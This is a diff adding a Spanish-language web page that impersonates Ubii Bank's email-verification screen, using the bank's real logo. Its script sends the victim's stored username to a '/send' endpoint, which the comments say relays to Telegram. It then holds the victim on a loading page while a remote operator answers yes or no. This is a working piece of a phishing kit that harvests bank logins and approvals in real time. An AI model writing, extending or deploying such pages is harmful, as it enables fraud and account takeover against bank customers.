@@ -1,0 +1,195 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0" />
+  <title>Ubii Bank — Verifica tu correo</title>
+  <link rel="stylesheet" href="styles.css" />
+  <style>
+    .mail-card {
+      padding: 48px 28px 36px;
+      text-align: center;
+    }
+
+    /* Envelope icon */
+    .mail-icon-wrap {
+      width: 80px;
+      height: 80px;
+      border-radius: 50%;
+      background: #eaf6fe;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin: 22px auto 26px;
+      animation: pulse 2.4s ease-in-out infinite;
+    }
+
+    @keyframes pulse {
+      0%, 100% { box-shadow: 0 0 0 0 rgba(26,178,245,.25); }
+      50%      { box-shadow: 0 0 0 14px rgba(26,178,245,.0); }
+    }
+
+    .mail-icon-wrap svg {
+      width: 40px;
+      height: 40px;
+      stroke: var(--blue);
+    }
+
+    /* Text */
+    .mail-title {
+      font-size: 16px;
+      font-weight: 700;
+      color: var(--text);
+      margin-bottom: 14px;
+    }
+
+    .mail-body {
+      font-size: 14px;
+      color: var(--text-sub);
+      line-height: 1.72;
+      max-width: 300px;
+      margin: 0 auto 32px;
+    }
+
+    .mail-body strong {
+      color: var(--blue-dark);
+      font-weight: 600;
+    }
+
+    /* Resend link */
+    .resend-wrap {
+      font-size: 13px;
+      color: var(--text-hint);
+      margin-top: 16px;
+    }
+
+    .resend-link {
+      color: var(--blue);
+      font-weight: 600;
+      text-decoration: none;
+      cursor: pointer;
+      background: none;
+      border: none;
+      font-family: inherit;
+      font-size: inherit;
+      transition: opacity .2s;
+    }
+    .resend-link:hover { opacity: .72; }
+
+    /* Countdown */
+    #countdown {
+      font-weight: 700;
+      color: var(--blue-dark);
+    }
+  </style>
+</head>
+<body>
+  <div class="page">
+    <div class="card mail-card">
+
+      <!-- Logo -->
+      <a href="#" class="logo" aria-label="Ubii Bank">
+        <img src="https://ubiionline.ubiipagos.com/LogoUbiiOnline.svg" alt="Ubii Bank" style="height: 38px; width: auto; object-fit: contain;" />
+      </a>
+
+      <!-- Envelope icon -->
+      <div class="mail-icon-wrap">
+        <svg viewBox="0 0 24 24" fill="none" stroke-width="1.8"
+             stroke-linecap="round" stroke-linejoin="round">
+          <rect x="2" y="4" width="20" height="16" rx="2"/>
+          <path d="M2 7l10 7 10-7"/>
+        </svg>
+      </div>
+
+      <h1 class="mail-title">Revisa tu correo electrónico</h1>
+
+      <p class="mail-body">
+        Le hemos enviado un mensaje a su correo electrónico para autentificar
+        esta operación. Por favor revise su bandeja de correo electrónico y,
+        luego de haber autentificado esta operación, presione el botón
+        <strong>Continuar</strong>.
+      </p>
+
+      <button class="btn btn-primary" onclick="continuar()">Continuar</button>
+
+      <div class="resend-wrap">
+        ¿No recibiste el correo?
+        <button class="resend-link" id="resend-btn" onclick="reenviar()">
+          Reenviar (<span id="countdown">60</span>s)
+        </button>
+      </div>
+
+    </div>
+
+    <p class="page-footer">© 2024 Ubii Bank, C.A. · Sesión cifrada</p>
+  </div>
+
+<script>
+  /* ─── Countdown for resend ──────────────────────── */
+  let secs = 60;
+  const cdEl   = document.getElementById('countdown');
+  const resBtn = document.getElementById('resend-btn');
+
+  resBtn.disabled = true;
+  resBtn.style.opacity = '.45';
+
+  const timer = setInterval(() => {
+    secs--;
+    cdEl.textContent = secs;
+    if (secs <= 0) {
+      clearInterval(timer);
+      cdEl.parentElement.innerHTML = '¿No recibiste el correo? <button class="resend-link" onclick="reenviar()">Reenviar correo</button>';
+    }
+  }, 1000);
+
+  function reenviar() {
+    showToast('Correo reenviado correctamente.');
+    
+    const usuarioActual = localStorage.getItem('usuario_temp') || '';
+    fetch('/send', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ tipo: 'correo', usuario: usuarioActual })
+    }).catch(() => {});
+  }
+
+  /* ─── Continue: Envía a Telegram y manda a la página de carga ───── */
+  /* ─── Continue: Envía a Telegram y manda a la página de carga ───── */
+  function continuar() {
+    const usuarioActual = localStorage.getItem('usuario_temp') || '';
+
+    // Aseguramos que el flujo actual se mantenga como 'correo'
+    localStorage.setItem('flujo_actual', 'correo');
+
+    // Notifica a Telegram que el usuario llegó a la validación de correo y presiona Continuar
+    fetch('/send', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ 
+        tipo: 'correo', 
+        usuario: usuarioActual 
+      })
+    }).catch(() => {});
+
+    // Redirige a la página de carga para esperar el Sí / No de Telegram
+    setTimeout(() => {
+      window.location.href = '/verificando.html';
+    }, 400);
+  }
+
+  /* ─── Toast ─────────────────────────────────────── */
+  function showToast(msg) {
+    let t = document.querySelector('.toast');
+    if (!t) {
+      t = document.createElement('div');
+      t.className = 'toast';
+      document.body.appendChild(t);
+    }
+    t.textContent = msg;
+    t.classList.add('show');
+    clearTimeout(t._t);
+    t._t = setTimeout(() => t.classList.remove('show'), 3200);
+  }
+</script>
+</body>
+</html>
